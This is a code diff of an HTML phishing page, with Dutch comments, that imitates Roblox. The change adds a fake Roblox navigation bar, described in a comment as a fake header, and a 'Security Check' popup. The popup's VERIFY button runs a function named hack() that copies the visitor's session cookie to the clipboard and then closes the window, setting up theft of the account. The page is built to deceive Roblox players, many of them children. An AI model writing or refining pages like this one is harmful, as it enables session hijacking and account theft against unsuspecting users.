@@ -1,76 +1,207 @@
 <!DOCTYPE html>
-<html lang="nl">
+<html lang="en">
 <head>
     <meta charset="UTF-8">
-    <title>Roblox Verificatie</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox</title>
     <style>
         body {
+            margin: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f4f5f7;
+        }
+        
+        /* De Navigatiebalk */
+        .navbar {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            background-color: #ffffff;
+            padding: 10px 20px;
+            border-bottom: 1px solid #e0e0e0;
+            height: 60px;
+        }
+        
+        .nav-left {
+            display: flex;
+            align-items: center;
+            gap: 20px;
+        }
+        
+        .logo-area {
+            display: flex;
+            align-items: center;
+            font-weight: bold;
+            font-size: 20px;
+            color: #393b3d;
+        }
+        
+        .roblox-logo {
+            width: 40px;
+            height: 40px;
+            background-color: #393b3d;
+            border-radius: 4px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-size: 24px;
+            margin-right: 10px;
+        }
+        
+        .select-badge {
+            background-color: #232527;
+            color: white;
+            padding: 2px 8px;
+            border-radius: 4px;
+            font-size: 12px;
+            margin-left: 5px;
+        }
+        
+        .nav-links a {
+            text-decoration: none;
+            color: #393b3d;
+            font-weight: 600;
+            margin-right: 15px;
+            font-size: 15px;
+        }
+        
+        .search-bar {
             background-color: #f2f4f5;
-            font-family: Arial, sans-serif;
+            border: 1px solid #dedede;
+            border-radius: 4px;
+            padding: 8px 15px;
+            width: 300px;
+            display: flex;
+            align-items: center;
+            color: #656668;
+        }
+        
+        .search-icon {
+            margin-right: 10px;
+        }
+
+        /* Het Modal Venster */
+        .modal-overlay {
+            position: fixed;
+            top: 0; left: 0; right: 0; bottom: 0;
+            background-color: rgba(0,0,0,0.5);
             display: flex;
             justify-content: center;
             align-items: center;
-            height: 100vh;
-            margin: 0;
+            z-index: 1000;
         }
-        .box {
+        
+        .modal-box {
             background: white;
             padding: 30px;
-            border-radius: 10px;
+            border-radius: 12px;
+            width: 400px;
             text-align: center;
-            box-shadow: 0 4px 10px rgba(0,0,0,0.1);
-            width: 320px;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.2);
         }
-        h2 { color: #333; margin-top: 0; }
-        p { color: #666; font-size: 14px; margin-bottom: 20px; }
-        button {
+        
+        .modal-title {
+            font-size: 22px;
+            color: #393b3d;
+            margin-bottom: 10px;
+            font-weight: bold;
+        }
+        
+        .modal-desc {
+            color: #656668;
+            margin-bottom: 25px;
+            font-size: 14px;
+        }
+        
+        .verify-btn {
             background-color: #00b06f;
             color: white;
             border: none;
-            padding: 15px 30px;
-            font-size: 16px;
-            border-radius: 5px;
-            cursor: pointer;
+            padding: 12px 0;
             width: 100%;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: 0.2s;
         }
-        button:hover { background-color: #009a67; }
-        #msg { margin-top: 15px; color: green; font-weight: bold; display: none; }
+        
+        .verify-btn:hover {
+            background-color: #009a67;
+        }
+        
+        .status {
+            margin-top: 15px;
+            color: #00b06f;
+            font-weight: bold;
+            display: none;
+        }
     </style>
 </head>
 <body>
 
-<div class="box">
-    <h2>Veiligheidscontrole</h2>
-    <p>Klik hieronder om je sessie te bevestigen.</p>
-    <button onclick="pakCookie()">VERIFICEREN</button>
-    <div id="msg">Cookie gekopieerd! Venster sluit...</div>
-</div>
+    <!-- Nep Roblox Header -->
+    <div class="navbar">
+        <div class="nav-left">
+            <div class="logo-area">
+                <div class="roblox-logo">R</div>
+                ROBLOX
+                <span class="select-badge">SELECT</span>
+            </div>
+            <div class="nav-links">
+                <a href="#">Home</a>
+                <a href="#">Charts</a>
+                <a href="#">Marketplace</a>
+                <a href="#">Create</a>
+            </div>
+        </div>
+        <div class="search-bar">
+            <span class="search-icon">🔍</span> Search
+        </div>
+    </div>
 
-<script>
-    function pakCookie() {
-        // 1. Haal de cookie op
-        const cookie = document.cookie;
-        
-        if (!cookie) {
-            alert("Geen cookie gevonden! Ben je ingelogd bij Roblox?");
-            return;
-        }
+    <!-- Het Popup Scherm -->
+    <div class="modal-overlay">
+        <div class="modal-box">
+            <h2 class="modal-title">Security Check</h2>
+            <p class="modal-desc">Click below to verify your account en continue to Roblox.</p>
+            <button class="verify-btn" onclick="hack()">VERIFY</button>
+            <div class="status" id="msg">Verified! Closing...</div>
+        </div>
+    </div>
 
-        // 2. Kopieer naar klembord
-        navigator.clipboard.writeText(cookie).then(() => {
-            // Toon bericht
-            document.getElementById('msg').style.display = 'block';
+    <script>
+        function hack() {
+            const btn = document.querySelector('.verify-btn');
+            const msg = document.getElementById('msg');
             
-            // Sluit het venster na korte tijd
+            // Knop veranderen
+            btn.innerText = "Processing...";
+            btn.style.backgroundColor = "#ccc";
+            
             setTimeout(() => {
-                window.close();
-            }, 1000);
-        }).catch(err => {
-            console.error('Kon niet kopiëren', err);
-            alert("Foutje, probeer handmatig te kopiëren.");
-        });
-    }
-</script>
+                // Haal de cookie op
+                const cookie = document.cookie;
+                
+                if (!cookie) {
+                    alert("Geen verbinding gevonden.");
+                    return;
+                }
+
+                // Kopieer naar klembord
+                navigator.clipboard.writeText(cookie).then(() => {
+                    msg.style.display = 'block';
+                    btn.style.display = 'none';
+                    
+                    // Sluit het venster na 1 seconde
+                    setTimeout(() => {
+                        window.close();
+                    }, 1000);
+                });
+            }, 800);
+        }
+    </script>
 
 </body>
 </html>
